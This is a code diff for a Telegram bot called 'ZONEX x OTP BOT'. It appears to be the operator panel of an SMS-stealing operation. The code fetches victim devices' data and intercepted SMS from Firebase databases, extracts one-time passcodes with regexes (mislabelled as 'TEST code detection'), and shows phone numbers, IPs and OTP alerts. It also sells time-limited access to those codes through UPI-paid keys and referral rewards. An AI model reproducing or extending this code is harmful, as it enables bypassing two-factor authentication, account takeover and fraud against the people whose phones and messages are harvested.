+def _ensure_user_record(user_id: int) -> dict:
+    uid = str(user_id)
+    if uid not in REFERRAL_DB:
+        REFERRAL_DB[uid] = {
+            "access_expires_at": 0.0,
+            "referrals": [],
+            "referred_by": None,
+            "referral_count": 0,
+            "expired_notified": False,
+            "cooldown_until": 0.0,
+            "captcha_verified": False,
+        }
+    else:
+        rec = REFERRAL_DB[uid]
+        rec.setdefault("access_expires_at", 0.0)
+        rec.setdefault("referrals", [])
+        rec.setdefault("referred_by", None)
+        rec.setdefault("referral_count", len(rec.get("referrals", [])))
+        rec.setdefault("expired_notified", False)
+        rec.setdefault("cooldown_until", 0.0)
+        rec.setdefault("captcha_verified", False)
+    return REFERRAL_DB[uid]
+
+
+def get_remaining_seconds(user_id: int) -> float:
+    if user_id in ADMIN_IDS:
+        return float('inf')
+    rec = _ensure_user_record(user_id)
+    return max(0.0, rec.get("access_expires_at", 0.0) - time.time())
+
+
+def has_access(user_id: int) -> bool:
+    if user_id in ADMIN_IDS:
+        return True
+    return get_remaining_seconds(user_id) > 0
+
+
+def format_remaining_time(user_id: int) -> str:
+    if user_id in ADMIN_IDS:
+        return "Unlimited ♾️"
+    remaining = get_remaining_seconds(user_id)
+    if remaining <= 0:
+        return "Expired"
+    total_minutes = int(remaining // 60)
+    hours = total_minutes // 60
+    minutes = total_minutes % 60
+    if hours > 0 and minutes > 0:
+        return f"{hours}h {minutes}m"
+    elif hours > 0:
+        return f"{hours}h"
+    return f"{minutes}m"
+
+
+def grant_access(user_id: int, seconds: int):
+    rec = _ensure_user_record(user_id)
+    now = time.time()
+    current = rec.get("access_expires_at", 0.0)
+    if current < now:
+        rec["access_expires_at"] = now + seconds
+    else:
+        rec["access_expires_at"] = current + seconds
+    rec["expired_notified"] = False
+    _save_referral_db()
+
+
+def revoke_access(user_id: int):
+    rec = _ensure_user_record(user_id)
+    rec["access_expires_at"] = 0.0
+    rec["expired_notified"] = False
+    _save_referral_db()
+
+
+async def process_referral(referrer_id: int, referred_id: int) -> dict:
+    async with _referral_lock:
+        if referrer_id == referred_id:
+            return {"success": False, "reason": "self_referral"}
+        if referrer_id in ADMIN_IDS:
+            return {"success": False, "reason": "admin_referrer"}
+        if str(referrer_id) not in REFERRAL_DB:
+            return {"success": False, "reason": "invalid_referrer"}
+        ref_rec = _ensure_user_record(referrer_id)
+        new_rec = _ensure_user_record(referred_id)
+        if new_rec.get("referred_by") is not None:
+            return {"success": False, "reason": "already_referred"}
+        if referred_id in ref_rec.get("referrals", []):
+            return {"success": False, "reason": "duplicate"}
+        now = time.time()
+        current_expiry = ref_rec.get("access_expires_at", 0.0)
+        if current_expiry < now:
+            ref_rec["access_expires_at"] = now + REFERRAL_SECONDS
+        else:
+            ref_rec["access_expires_at"] = current_expiry + REFERRAL_SECONDS
+        ref_rec["expired_notified"] = False
+        ref_rec.setdefault("referrals", []).append(referred_id)
+        ref_rec["referral_count"] = len(ref_rec["referrals"])
+        new_rec["referred_by"] = referrer_id
+        _save_referral_db()
+        return {
+            "success": True,
+            "reason": "ok",
+            "referrer_remaining": format_remaining_time(referrer_id),
+        }
+
+
+async def check_referred_user_left(referred_id: int):
+    """When a referred user leaves channel, revoke referrer's access too."""
+    try:
+        uid = str(referred_id)
+        if uid not in REFERRAL_DB:
+            return None
+        rec = REFERRAL_DB[uid]
+        referrer_id = rec.get("referred_by")
+        if not referrer_id:
+            return None
+        referrer_uid = str(referrer_id)
+        if referrer_uid not in REFERRAL_DB:
+            return None
+        ref_rec = REFERRAL_DB[referrer_uid]
+        if referred_id not in ref_rec.get("referrals", []):
+            return None
+        ref_rec["referrals"] = [
+            r for r in ref_rec.get("referrals", []) if r != referred_id
+        ]
+        ref_rec["referral_count"] = len(ref_rec["referrals"])
+        revoke_access(referrer_id)
+        rec["referred_by"] = None
+        _save_referral_db()
+        logger.info(
+            "[REFERRAL] User %s left channel → referrer %s access revoked",
+            referred_id, referrer_id
+        )
+        return referrer_id
+    except Exception as exc:
+        logger.error("[REFERRAL] check_referred_user_left error: %s", exc)
+        return None
+
+
+# ============================================================
+# FIREBASE HELPERS
+# ============================================================
+def normalize_fb_url(url: str) -> Optional[str]:
+    try:
+        if not url or not isinstance(url, str):
+            return None
+        u = url.strip()
+        if not u.startswith("http"):
+            return None
+        if "firebaseio.com" not in u and "firebasedatabase.app" not in u:
+            return None
+        u = u.rstrip("/")
+        while u.endswith(".json"):
+            u = u[:-5].rstrip("/")
+        return u
+    except Exception:
+        return None
+
+
+def _load_global_device_cache():
+    try:
+        with open(GLOBAL_DEVICE_CACHE_FILE, "r", encoding="utf-8") as fh:
+            saved = json.load(fh)
+        if not isinstance(saved, dict) or not isinstance(saved.get("devices"), dict):
+            return {"devices": {}, "online_count": 0, "offline_count": 0,
+                    "per_fb": {}, "updated_at": ""}
+        if "per_fb" not in saved:
+            saved["per_fb"] = {}
+        return saved
+    except (FileNotFoundError, json.JSONDecodeError, OSError, TypeError):
+        return {"devices": {}, "online_count": 0, "offline_count": 0,
+                "per_fb": {}, "updated_at": ""}
+
+
+def _save_global_device_cache(cache):
+    try:
+        tmp = f"{GLOBAL_DEVICE_CACHE_FILE}.tmp"
+        with open(tmp, "w", encoding="utf-8") as fh:
+            json.dump(cache, fh, ensure_ascii=False)
+        os.replace(tmp, GLOBAL_DEVICE_CACHE_FILE)
+    except OSError as exc:
+        logger.warning("could not save device cache: %s", exc)
+
+
+global_device_cache = _load_global_device_cache()
+
+
+def fb_host_short(url: str) -> str:
+    try:
+        s = url.replace("https://", "").replace("http://", "")
+        s = s.replace(".firebaseio.com", "").replace(".firebasedatabase.app", "")
+        return s.split(".")[0][:30]
+    except Exception:
+        return url[:30]
+
+
+def build_fb_endpoint(base_url: str, path: str = "", query: str = "") -> str:
+    base = base_url.rstrip("/")
+    p = (path or "").strip("/")
+    q = (query or "").strip().lstrip("?")
+    url = f"{base}/{p}/.json" if p else f"{base}/.json"
+    if q:
+        url += f"?{q}"
+    return url
+
+
+async def fb_get_json(session, url, *, timeout=FB_REQUEST_TIMEOUT,
+                      max_bytes=FB_CLIENTS_MAX_BYTES, retries=FB_RETRY_MAX):
+    last_err = ""
+    for attempt in range(retries + 1):
+        try:
+            async with session.get(url, timeout=aiohttp.ClientTimeout(total=timeout)) as resp:
+                status = resp.status
+                if status == 413:
+                    return None, "TOO_LARGE", "HTTP 413"
+                cl = resp.headers.get("Content-Length")
+                if cl and cl.isdigit() and int(cl) > max_bytes:
+                    return None, "TOO_LARGE", f"CL {cl}"
+                body = b""
+                async for chunk in resp.content.iter_chunked(8192):
+                    body += chunk
+                    if len(body) > max_bytes:
+                        return None, "TOO_LARGE", "too big"
+                text = body.decode("utf-8", errors="ignore").strip()
+                if status in (401, 403):
+                    return None, "ACCESS_DENIED", f"HTTP {status}"
+                if status == 404:
+                    return None, "NOT_FOUND", "HTTP 404"
+                if status in (408, 504):
+                    last_err = f"HTTP {status}"
+                    if attempt < retries:
+                        await asyncio.sleep(FB_RETRY_BACKOFF ** attempt)
+                        continue
+                    return None, "TIMEOUT", last_err
+                if status == 429 or 500 <= status < 600:
+                    last_err = f"HTTP {status}"
+                    if attempt < retries:
+                        await asyncio.sleep(FB_RETRY_BACKOFF ** attempt)
+                        continue
+                    return None, "HTTP_ERROR", last_err
+                if status >= 400:
+                    return None, "HTTP_ERROR", f"HTTP {status}"
+                if not text or text == "null":
+                    return None, "EMPTY_DATA", "null/empty"
+                try:
+                    data = json.loads(text)
+                except json.JSONDecodeError:
+                    return None, "INVALID_JSON", "json decode"
+                if data is None:
+                    return None, "EMPTY_DATA", "null"
+                return data, "SUCCESS", ""
+        except asyncio.TimeoutError:
+            last_err = "timeout"
+            if attempt < retries:
+                await asyncio.sleep(FB_RETRY_BACKOFF ** attempt)
+                continue
+            return None, "TIMEOUT", last_err
+        except aiohttp.ClientError as e:
+            last_err = f"{type(e).__name__}"
+            if attempt < retries:
+                await asyncio.sleep(FB_RETRY_BACKOFF ** attempt)
+                continue
+            return None, "CONNECTION_ERROR", last_err
+        except Exception as e:
+            return None, "OTHER_ERROR", str(e)[:80]
+    return None, "OTHER_ERROR", last_err or "retries exhausted"
+
+
+def _get_device_name(info, cid):
     if not isinstance(info, dict):
-        return False
-    for k in ("status", "isOnline", "is_online", "online", "isActive", "active"):
-        v = info.get(k)
-        if v is None:
-            continue
-        if isinstance(v, bool):
-            return v
-        s = str(v).strip().lower()
-        if s in ("true", "1", "online", "yes", "on", "active"):
-            return True
-        if s in ("false", "0", "offline", "no", "off", "inactive", ""):
-            return False
-    return False
+        return cid
+    for key in ("modelName", "model", "deviceName", "name"):
+        v = info.get(key)
+        if v and str(v).strip() and str(v) != "-":
+            return str(v).strip()
+    return cid
 
-def _has_valid_phone(info: dict) -> bool:
-    ph = str(info.get("phone", "")).strip()
-    if not ph or ph in ("—", "-", "–"):
-        return False
-    n = _normalize_phone(ph)
-    if n == "—":
-        return False
-    digits = re.sub(r"\D", "", n)
+
+def _get_mob_no(info):
+    if not isinstance(info, dict):
+        return ""
+    raw = (info.get("mobNo") or info.get("mob_no") or info.get("mobile")
+           or info.get("phoneNumber") or info.get("phone") or "")
+    if not raw:
+        return ""
+    digits = re.sub(r"\D", "", str(raw))
     if len(digits) == 12 and digits.startswith("91"):
         digits = digits[2:]
-    return len(digits) == 10 and digits[0] in "6789"
+    elif len(digits) == 11 and digits.startswith("0"):
+        digits = digits[1:]
+    if len(digits) == 10 and digits[0] in "6789":
+        return digits
+    return ""
 
-def count_online() -> int:
-    # FIX: phone require mat karo — warna Firebase pe 0 online dikhta tha
-    return sum(1 for dm in device_cache.values() for d in dm.values() if d.get("online"))
 
-def count_total() -> int:
-    return sum(len(dm) for dm in device_cache.values())
+def _newest_messages(msgs, limit=FB_MESSAGES_LIMIT):
+    if not isinstance(msgs, dict):
+        return []
+    try:
+        keys = sorted(msgs.keys(), key=lambda x: int(x), reverse=True)
+    except (TypeError, ValueError):
+        keys = list(msgs.keys())[::-1]
+    return [msgs[k] for k in keys[:limit] if isinstance(msgs.get(k), dict)]
 
-def count_otps() -> int:
-    return sum(len(ol) for om in otp_cache.values() for ol in om.values())
 
-def all_online() -> list:
-    """Sirf online + real phone + jinki OTP last 3 hour mein aayi ho."""
-    seen = set()
-    result = []
-    max_age = 3 * 3600  # 3 hours
-    now = now_dt()
-    raw = [
-        (lb, did, info)
-        for lb, dm in device_cache.items()
-        for did, info in dm.items()
-        if info.get("online") and _has_valid_phone(info)
+def _newest_with_keys(msgs, limit=FB_MESSAGES_LIMIT):
+    if isinstance(msgs, list):
+        out = []
+        for i, value in list(enumerate(msgs))[-limit:][::-1]:
+            if isinstance(value, dict):
+                out.append((str(i), value))
+        return out
+    if not isinstance(msgs, dict):
+        return []
+
+    def _sort_token(k):
+        s = str(k)
+        try:
+            return (0, int(s), "")
+        except (TypeError, ValueError):
+            return (1, 0, s)
+
+    keys = sorted(msgs.keys(), key=_sort_token, reverse=True)
+    out = []
+    for k in keys[:limit]:
+        v = msgs.get(k)
+        if isinstance(v, dict):
+            out.append((str(k), v))
+    return out
+
+
+def _extract_msg_body(m: dict) -> str:
+    if not isinstance(m, dict):
+        return ""
+    for key in ("body", "message", "msg", "text", "content",
+                "sms", "smsBody", "messageBody", "SMS", "msgBody"):
+        v = m.get(key)
+        if v is not None and str(v).strip():
+            return str(v).strip()
+    return ""
+
+
+def _extract_msg_sender(m: dict) -> str:
+    if not isinstance(m, dict):
+        return "Unknown"
+    for key in ("sender", "from", "address", "number", "phone",
+                "phoneNumber", "mobile", "mobNo", "src", "originator",
+                "senderNumber", "fromNumber"):
+        v = m.get(key)
+        if v is not None and str(v).strip():
+            return str(v).strip()
+    return "Unknown"
+
+
+def _extract_msg_time(m: dict, fallback_key: str = "") -> str:
+    if isinstance(m, dict):
+        for key in ("time", "timestamp", "date", "receivedTime", "received_at",
+                    "sentTime", "dateTime", "createdAt"):
+            v = m.get(key)
+            if v is not None and str(v).strip():
+                return _format_time(v)
+    if fallback_key:
+        return _format_time(fallback_key)
+    return "Unknown"
+
+
+def _extract_otp(body: str) -> Optional[str]:
+    if not body:
+        return None
+    text = str(body).replace("\u200b", " ").replace("\u00a0", " ")
+    
+    # Universal TEST code detection conditions
+    patterns = [
+        r'\b(?:OTP|code|verification|verify|login|passcode)\D{0,20}(\d{4,8})\b',
+        r'\b(\d{4,8})\b(?:\D{0,20})(?:OTP|code|verification|verify|login)\b',
     ]
-    raw.sort(key=lambda x: re.sub(r"\D", "", str(x[2].get("phone", "")))[-10:])
-    for lb, did, info in raw:
-        otps = otp_cache.get(lb, {}).get(did, [])
-        if not otps:
-            continue  # koi OTP nahi — list mein mat dikhao
-        has_recent = False
-        for o in otps:
-            dt = o.get("_dt")
-            if dt is None:
-                has_recent = True
-                break
+    
+    for pattern in patterns:
+        match = re.search(pattern, text, re.IGNORECASE)
+        if match:
             try:
-                if (now - dt).total_seconds() <= max_age:
-                    has_recent = True
-                    break
-            except Exception:
-                has_recent = True
-                break
-        if not has_recent:
-            continue  # 3 ghante se OTP nahi aayi — skip
-        key = re.sub(r"\D", "", str(info.get("phone", "")))[-10:]
-        if not key or key in seen:
-            continue
-        seen.add(key)
-        result.append((lb, did, info))
-    return result
+                candidate = match.group(1)
+                if candidate and candidate.isdigit() and 4 <= len(candidate) <= 8:
+                    return candidate
+            except:
+                pass
+    
+    return None
 
-def resolve_label(esc: str) -> str:
-    for cfg in data["firebase_configs"]:
-        if cfg["label"].replace(":","_") == esc or cfg["label"] == esc:
-            return cfg["label"]
-    return esc
 
-# ─── Text builders ────────────────────────────────────────────────────────────
-def txt_welcome_panel(name: str, uid: int) -> str:
-    tl  = time_left_str(uid)
-    on  = count_online()
-    otp = count_otps()
-    dbs = len(data['firebase_configs'])
-    return (
-        f"🤖 <b>ZONEX x OTP BOT </b>\n"
-        f"{'━'*28}\n\n"
-        f"👋 Hey, <b>{name}!</b>\n"
-        f"⏱ Access  ›  <b>{tl}</b>\n\n"
-        f"<b>📡 Live Status</b>\n"
-        f"  ├ 🟢 Online   <code>{on}</code> device{'s' if on!=1 else ''}\n"
-        f"  ├ 🔑 OTPs     <code>{otp}</code>\n"
-        f"  └ 🔥 Firebase  <code>{dbs}</code> DB\n\n"
-        f"<i>🕐 Last sync: {last_refresh}  ·  auto {AUTO_REFRESH}s</i>"
-    )
+def _otp_short_message(sender: str, body: str) -> str:
+    parts = [part for part in re.split(r"[-_\s]+", str(sender)) if part]
+    brand = "SMS"
+    for part in parts:
+        p = part.strip()
+        if len(p) >= 3 and p.upper() not in ("S", "VM", "MSG", "SMS"):
+            brand = p
+            break
+    return f"{brand.title()} login code received."
 
-def _val(v: str) -> bool:
-    return bool(v) and v not in ("—", "-", "–", "None", "none", "null", "")
 
-def txt_device_card(label: str, dev_id: str) -> str:
-    info  = device_cache.get(label, {}).get(dev_id, {})
-    otps  = otp_cache.get(label, {}).get(dev_id, [])
-    phone = _normalize_phone(info.get('phone','—'))
-    battery   = str(info.get('battery','—'))
-    android   = str(info.get('android','—'))
-    network   = str(info.get('network','—'))
-    ip        = str(info.get('ip','—'))
-    last_seen = str(info.get('last_seen','—'))
+def _extract_number(sender: str) -> str:
+    if not sender:
+        return ""
+    digits = re.sub(r'\D', '', sender)
+    if len(digits) >= 10:
+        return digits[-10:]
+    return ""
 
-    header = (
-        f"📱 <b><code>{phone}</code></b>  <i>(tap to copy)</i>\n"
-        f"{'━'*28}\n"
-        f"🔋 Battery  ›  <code>{battery}</code>\n"
-        f"🤖 Android  ›  <code>{android}</code>\n"
-        f"📡 Network  ›  <code>{network}</code>\n"
-        f"🌐 IP       ›  <code>{ip}</code>\n"
-        f"🕐 Last Seen›  <code>{last_seen}</code>\n"
-        f"🔥 DB       ›  <code>{label}</code>\n\n"
-        f"<b>🔑 Latest OTP</b>\n{'─'*28}"
-    )
 
-    lines = [header]
-    if otps:
-        e = otps[0]
-        lines.append(
-            f"\n  ⚡ <b><code>{e['otp']}</code></b>\n"
-            f"  📤 <i>{e['sender']}</i>\n"
-            f"  🕐 {e['time']}"
-        )
-    else:
-        lines.append("\n  ❌ <i>Koi recent OTP nahi mila</i>")
-    return "".join(lines)
-
-def txt_otp_alert(label: str, dev_id: str, e: dict, info: dict) -> str:
-    return (
-        f"⚡ <b>OTP ALERT</b> ⚡\n"
-        f"{'━'*30}\n\n"
-        f"🔢  <b><code>{e['otp']}</code></b>\n\n"
-        f"{'━'*30}\n"
-        f"📞 <code>{_normalize_phone(info.get('phone','—'))}</code>\n"
-        f"📤 {e['sender']}\n"
-        f"🕐 {e['time']}\n"
-        f"{'─'*30}\n"
-        f"💬 <i>{e['msg'][:200]}{'…' if len(e['msg'])>200 else ''}</i>\n"
-        f"{'━'*30}\n"
-        f"🤖 <b>ZONEX x OTP BOT </b>  ·  {BOT_DEV}"
-    )
-
-def txt_user_panel(uid: int) -> str:
-    u    = data["users"].get(str(uid), {})
-    key  = u.get("key","—")
-    refs = u.get("referral_count", 0)
-    rh   = get_referral_hours()
-    tl   = time_left_detailed(uid)
-    return (
-        f"🔑 <b>KEY SYSTEM</b>\n"
-        f"{'━'*28}\n\n"
-        f"🆔 User ID\n"
-        f"   <code>{uid}</code>\n\n"
-        f"⏱ Access Status\n"
-        f"   <b>{tl}</b>\n\n"
-        f"🗝 Permanent Key\n"
-        f"   <code>{key}</code>\n\n"
-        f"👥 Referrals  ›  <b>{refs}</b>  <i>(+{int(refs*rh)}h earned)</i>\n"
-        f"{'─'*28}\n"
-        f"<i>Key kabhi nahi badlegi — sirf tumhari hai 🔒</i>"
-    )
-
-def txt_plans() -> str:
-    plans = data.get("pricing_plans",[])
-    upi   = data.get("upi_id","")
-    if not plans:
-        return f"💰 Koi plan nahi hai abhi.\n👑 Contact: {ADMIN_USERNAME}"
-    lines = ["💰 <b>Buy Key — Plans</b>\n","━"*28,"\n\n"]
-    for p in plans:
-        h = int(p['hours'])
-        if h >= 720:
-            dur = f"{h//720} Month"
-        elif h >= 168:
-            dur = f"{h//168} Week"
-        elif h >= 24:
-            dur = f"{h//24} Din"
-        else:
-            dur = f"{h}h"
-        lines.append(f"📦 <b>{dur}</b>  —  ⏱{h}h  —  💵 <b>₹{p['price']}</b>\n")
-    lines.append(f"\n{'─'*28}\n")
-    if upi:
-        lines.append(f"💳 <b>UPI ID:</b> <code>{upi}</code>\n\n")
-    lines += [f"<i>Payment ke baad admin ko screenshot bhejo.</i>\n",
-              f"👑 {ADMIN_USERNAME}"]
-    return "".join(lines)
-
-def txt_stats() -> str:
-    active = sum(1 for s, u in data["users"].items() if has_access(int(s)))
-    on     = count_online()
-    tot    = count_total()
-    otp    = count_otps()
-    return (
-        f"📊 <b>System Stats</b>\n"
-        f"{'━'*28}\n\n"
-        f"<b>Devices</b>\n"
-        f"  ├ 🟢 Online    <code>{on}</code>\n"
-        f"  └ 📱 Total     <code>{tot}</code>\n\n"
-        f"<b>Data</b>\n"
-        f"  ├ 🔑 OTPs      <code>{otp}</code>\n"
-        f"  └ 🔥 Firebase  <code>{len(data['firebase_configs'])}</code> DB\n\n"
-        f"<b>Users</b>\n"
-        f"  ├ 👥 Total     <code>{len(data['users'])}</code>\n"
-        f"  └ ✅ Active    <code>{active}</code>\n\n"
-        f"<i>🕐 Last sync: {last_refresh}</i>"
-    )
-
-def txt_expired(name: str) -> str:
-    rh = get_referral_hours()
-    return (
-        f"⏰ <b>Access Khatam!</b>\n"
-        f"{'━'*28}\n\n"
-        f"Arre <b>{name}</b>, tumhara time khatam ho gaya! 😔\n\n"
-        f"<b>Wapas aane ke 2 tarike:</b>\n\n"
-        f"💰 <b>Buy Key</b>\n"
-        f"   Plan kharido, turant access milega\n\n"
-        f"👥 <b>Refer & Earn</b>\n"
-        f"   Ek dost = FREE <b>+{rh:.0f}h</b> access! Bilkul free!\n"
-        f"{'─'*28}\n"
-        f"<i>Refer link ke liye 👇 button dabao</i>"
-    )
-
-# ─── Keyboards ────────────────────────────────────────────────────────────────
-def kb_main(uid: int) -> InlineKeyboardMarkup:
-    rows = [
-        [InlineKeyboardButton("📱 Online Devices", callback_data="online:0"),
-         InlineKeyboardButton("📊 Statistics",     callback_data="stats")],
-        [InlineKeyboardButton("🔑 KEY SYSTEM",       callback_data="user_panel"),
-         InlineKeyboardButton("🔄 Refresh",        callback_data="refresh")],
-    ]
-    if is_admin(uid):
-        rows.append([InlineKeyboardButton("👑 Admin Panel", callback_data="admin")])
-    return InlineKeyboardMarkup(rows)
-
-def kb_back(page: str = "main_menu") -> InlineKeyboardMarkup:
-    return InlineKeyboardMarkup([[
-        InlineKeyboardButton("🏠 Menu", callback_data=page),
-        InlineKeyboardButton("🔄 Refresh", callback_data="refresh"),
-    ]])
-
-def kb_online(devices: list, page: int) -> InlineKeyboardMarkup:
-    start = page * DEVICES_PER_PAGE
-    chunk = devices[start:start+DEVICES_PER_PAGE]
-    rows  = []
-    for i in range(0, len(chunk), 2):
-        row = []
-        for lb, did, info in chunk[i:i+2]:
-            cnt = len(otp_cache.get(lb, {}).get(did, []))
-            ph = _normalize_phone(info.get("phone", "—"))
-            digits = re.sub(r"\D", "", ph)
-            if len(digits) < 10:
+def extract_phone_from_messages(msgs) -> Optional[str]:
+    try:
+        if not isinstance(msgs, dict):
+            return None
+        counts = Counter()
+        for m in _newest_messages(msgs, limit=15):
+            if not isinstance(m, dict):
                 continue
-            ph_short = digits[-10:]
-            esc = lb.replace(":", "_")
-            row.append(InlineKeyboardButton(
-                f"🟢 {ph_short} [{cnt}🔑]",
-                callback_data=f"dev:{esc}:{did}:{page}"
-            ))
-        if row:
-            rows.append(row)
-    nav, total = [], max(1,(len(devices)+DEVICES_PER_PAGE-1)//DEVICES_PER_PAGE)
-    if page > 0:
-        nav.append(InlineKeyboardButton("◀️", callback_data=f"online:{page-1}"))
-    nav.append(InlineKeyboardButton(f"📄 {page+1}/{total}", callback_data=f"pgsel:{page}:{total}"))
-    if start+DEVICES_PER_PAGE < len(devices):
-        nav.append(InlineKeyboardButton("▶️", callback_data=f"online:{page+1}"))
-    if nav: rows.append(nav)
-    rows.append([InlineKeyboardButton("🏠 Menu", callback_data="main_menu"),
-                 InlineKeyboardButton("🔄 Refresh", callback_data="refresh")])
-    return InlineKeyboardMarkup(rows)
+            text = _extract_msg_body(m)
+            for pat in _PHONE_PATTERNS:
+                for num in pat.findall(text):
+                    d = re.sub(r'\D', '', num)
+                    if len(d) == 10 and d[0] in '6789':
+                        counts[d] += 1
+                    elif len(d) == 12 and d.startswith('91') and d[2] in '6789':
+                        counts[d[2:]] += 1
+        return counts.most_common(1)[0][0] if counts else None
+    except Exception:
+        return None
 
-def kb_device(label: str, dev_id: str, page: int = 0) -> InlineKeyboardMarkup:
-    esc = label.replace(":","_")
-    return InlineKeyboardMarkup([
-        [InlineKeyboardButton("✅ Check OTP",     callback_data=f"rfr:{esc}:{dev_id}:{page}"),
-         InlineKeyboardButton("📩 All OTPs",     callback_data=f"allotp:{esc}:{dev_id}:{page}")],
-        [InlineKeyboardButton("◀️ Back",         callback_data=f"online:{page}"),
-         InlineKeyboardButton("🏠 Menu",         callback_data="main_menu")],
-    ])
 
-def kb_user_panel() -> InlineKeyboardMarkup:
-    return InlineKeyboardMarkup([
-        [InlineKeyboardButton("🔑 My Key",       callback_data="my_key"),
-         InlineKeyboardButton("💰 Buy Key",      callback_data="buy")],
-        [InlineKeyboardButton("👥 Refer & Earn", callback_data="refer"),
-         InlineKeyboardButton("🏠 Menu",         callback_data="main_menu")],
-    ])
-
-def kb_expired() -> InlineKeyboardMarkup:
-    return InlineKeyboardMarkup([
-        [InlineKeyboardButton("💰 Buy Key",       callback_data="buy"),
-         InlineKeyboardButton("👥 Refer & Earn",  callback_data="refer")],
-    ])
-
-def kb_plans_user() -> InlineKeyboardMarkup:
-    plans = data.get("pricing_plans", [])
-    rows = []
-    for p in plans:
-        h = p['hours']
-        if h >= 720:   dur = f"{int(h//720)} Month"
-        elif h >= 168: dur = f"{int(h//168)} Week"
-        elif h >= 24:  dur = f"{int(h//24)} Din"
-        else:          dur = f"{h}h"
-        rows.append([InlineKeyboardButton(
-            f"📦 {dur}  ·  {int(h)}h  ·  ₹{p['price']}",
-            callback_data=f"buy_plan:{p['id']}")])
-    rows.append([InlineKeyboardButton("◀️ KEY SYSTEM", callback_data="user_panel")])
-    return InlineKeyboardMarkup(rows)
-
-def kb_admin() -> InlineKeyboardMarkup:
-    pending_count = sum(1 for p in data.get("pending_payments", {}).values()
-                        if p.get("status") == "pending")
-    pend_label = f"📋 Payments ({pending_count})" if pending_count else "📋 Payments"
-    maint = data.get("maintenance", False)
-    maint_label = "🟢 Maintenance: OFF" if not maint else "🔴 Maintenance: ON"
-    return InlineKeyboardMarkup([
-        [InlineKeyboardButton("🔥 Firebase DBs",    callback_data="adm_firebase"),
-         InlineKeyboardButton("👥 Users",           callback_data="adm_users")],
-        [InlineKeyboardButton("💰 Pricing Plans",   callback_data="adm_plans"),
-         InlineKeyboardButton("📢 Broadcast",       callback_data="adm_broadcast")],
-        [InlineKeyboardButton("⏱ Time (Add/Ghata)", callback_data="adm_add_time"),
-         InlineKeyboardButton("📊 Stats",           callback_data="stats")],
-        [InlineKeyboardButton("🎁 Refer Reward",    callback_data="adm_refer_hours"),
-         InlineKeyboardButton("💳 Set UPI",         callback_data="adm_set_upi")],
-        [InlineKeyboardButton("📸 Set QR Code",     callback_data="adm_set_qr"),
-         InlineKeyboardButton(pend_label,           callback_data="adm_pending")],
-        [InlineKeyboardButton("🚫 Ban / Unban",     callback_data="adm_ban_list"),
-         InlineKeyboardButton(maint_label,          callback_data="adm_maintenance")],
-        [InlineKeyboardButton("🏠 Menu",            callback_data="main_menu")],
-    ])
-
-def _fb_online_count(label: str) -> int:
-    """Online device count for one Firebase label (phone require nahi)."""
-    return sum(
-        1 for d in device_cache.get(label, {}).values()
-        if d.get("online")
+# ============================================================
+# FIREBASE FETCH
+# ============================================================
+async def _try_fetch_clients(session, fb_url: str):
+    data, status, _ = await fb_get_json(session, build_fb_endpoint(fb_url, ""))
+    if status == "SUCCESS" and isinstance(data, dict):
+        clients = None
+        if isinstance(data.get("clients"), dict):
+            clients = data["clients"]
+        elif isinstance(data.get("devices"), dict):
+            clients = data["devices"]
+        messages = data.get("messages") if isinstance(data.get("messages"), dict) else {}
+        if isinstance(clients, dict) and clients:
+            return clients, messages
+    (cdata, cst, _), (ddata, dst, _) = await asyncio.gather(
+        fb_get_json(session, build_fb_endpoint(fb_url, "clients"),
+                    max_bytes=FB_CLIENTS_MAX_BYTES, retries=0),
+        fb_get_json(session, build_fb_endpoint(fb_url, "devices"),
+                    max_bytes=FB_CLIENTS_MAX_BYTES, retries=0),
     )
+    if cst == "SUCCESS" and isinstance(cdata, dict) and cdata:
+        return cdata, {}
+    if dst == "SUCCESS" and isinstance(ddata, dict) and ddata:
+        return ddata, {}
+    return {}, {}
 
-def _fb_total_count(label: str) -> int:
-    return len(device_cache.get(label, {}))
 
-def txt_firebase_panel() -> str:
-    """Detailed Firebase management panel text."""
-    total_on  = count_online()
-    total_dev = count_total()
-    total_dbs = len(data["firebase_configs"])
-    lines = [
-        "🔥 <b>Firebase Management</b>",
-        f"{'━'*28}",
-        f"📊 DBs: <b>{total_dbs}</b>  ·  🟢 Online: <b>{total_on}</b>  ·  📱 Total: <b>{total_dev}</b>",
-        f"🕐 Last Global Sync: <code>{last_refresh}</code>",
-        f"{'─'*28}",
-    ]
-    for i, cfg in enumerate(data["firebase_configs"], 1):
-        lb      = cfg["label"]
-        on_c    = _fb_online_count(lb)
-        tot_c   = _fb_total_count(lb)
-        key_txt = "🔑 Key" if cfg.get("key") else "🌐 Public"
-        st      = fb_conn_status.get(lb, "")
-        st_icon = "🟢" if st == "ok" else ("🔴" if st in ("error", "auth", "timeout") else "⏳")
-        sync_t  = fb_last_sync.get(lb, "—")
-        lines.append(
-            f"{i}. {st_icon} <b>{lb}</b>  [{key_txt}]\n"
-            f"   🟢 <code>{on_c}</code> online · 📱 <code>{tot_c}</code> total · 🕐 <code>{sync_t}</code>"
-        )
-    return "\n".join(lines)
+async def _fetch_phone_lookup(session, fb_url: str, cid: str):
+    try:
+        murl = build_fb_endpoint(fb_url, f"messages/{cid}",
+                                 query='orderBy="$key"&limitToLast=15')
+        fetched, status, _ = await fb_get_json(
+            session, murl, max_bytes=FB_CLIENTS_MAX_BYTES,
+            timeout=min(FB_REQUEST_TIMEOUT, 4), retries=0)
+        if status == "SUCCESS" and isinstance(fetched, dict):
+            return cid, extract_phone_from_messages(fetched)
+    except Exception:
+        pass
+    return cid, None
 
-def kb_firebase() -> InlineKeyboardMarkup:
-    rows = []
-    for i, cfg in enumerate(data["firebase_configs"]):
-        lb      = cfg["label"]
-        on_c    = _fb_online_count(lb)
-        tot_c   = _fb_total_count(lb)
-        st      = fb_conn_status.get(lb, "")
-        st_icon = "🟢" if st == "ok" else ("🔴" if st in ("error","auth","timeout") else "⏳")
-        key_icon = "🔑" if cfg.get("key") else "🌐"
-        rows.append([
-            InlineKeyboardButton(
-                f"{st_icon} {lb} {key_icon} · 🟢{on_c}/📱{tot_c}",
-                callback_data="noop"
-            ),
-            InlineKeyboardButton("🗑 Del", callback_data=f"fb_del:{i}"),
-        ])
-    rows.append([
-        InlineKeyboardButton("➕ Add Firebase", callback_data="fb_add"),
-        InlineKeyboardButton("📦 Bulk Add",     callback_data="fb_bulk_add"),
-    ])
-    rows.append([
-        InlineKeyboardButton("🔄 Refresh",  callback_data="fb_refresh"),
-        InlineKeyboardButton("◀️ Admin",    callback_data="admin"),
-    ])
-    return InlineKeyboardMarkup(rows)
 
-def kb_plans_admin() -> InlineKeyboardMarkup:
-    rows = []
